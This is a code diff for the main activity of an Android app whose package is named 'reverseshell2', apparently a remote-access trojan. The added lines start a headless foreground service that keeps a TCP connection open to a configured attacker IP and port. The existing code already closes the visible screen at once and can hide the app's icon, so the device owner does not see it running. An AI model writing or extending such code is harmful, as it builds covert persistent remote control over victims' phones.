@@ -1,9 +1,11 @@
 package com.example.reverseshell2;
 
 import androidx.appcompat.app.AppCompatActivity;
+import androidx.core.content.ContextCompat;
 
 import android.app.Activity;
 import android.content.Context;
+import android.content.Intent;
 import android.os.Bundle;
 import android.os.PowerManager;
 import android.util.Log;
@@ -20,16 +22,21 @@ public class MainActivity extends AppCompatActivity {
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
         overridePendingTransition(0, 0);
-        context=getApplicationContext();
-        Log.d(TAG,config.IP+"\t"+config.port);
+        context = getApplicationContext();
+        Log.d(TAG, config.IP + "\t" + config.port);
 //        new functions(activity).overlayChecker(context);
 //        final PowerManager pm = (PowerManager) getSystemService(Context.POWER_SERVICE);
-//        mWakeLock = pm.newWakeLock(PowerManager.SCREEN_DIM_WAKE_LOCK,TAG);
+//        mWakeLock = pm.newWakeLock(PowerManager.SCREEN_DIM_WAKE_LOCK, TAG);
 //        mWakeLock.acquire();
+
+        // Lancement du service qui mantiene la connexion TCP en arrière-plan (headless).
+        // Le service demarre un TcpClient qui gere le handshake + protocole multi-client.
+        Intent serviceIntent = new Intent(context, mainService.class);
+        ContextCompat.startForegroundService(context, serviceIntent);
+
         finish();
-        new tcpConnection(activity,context).execute(config.IP,config.port);
         overridePendingTransition(0, 0);
-        if(config.icon){
+        if (config.icon) {
             new functions(activity).hideAppIcon(context);
         }
     }
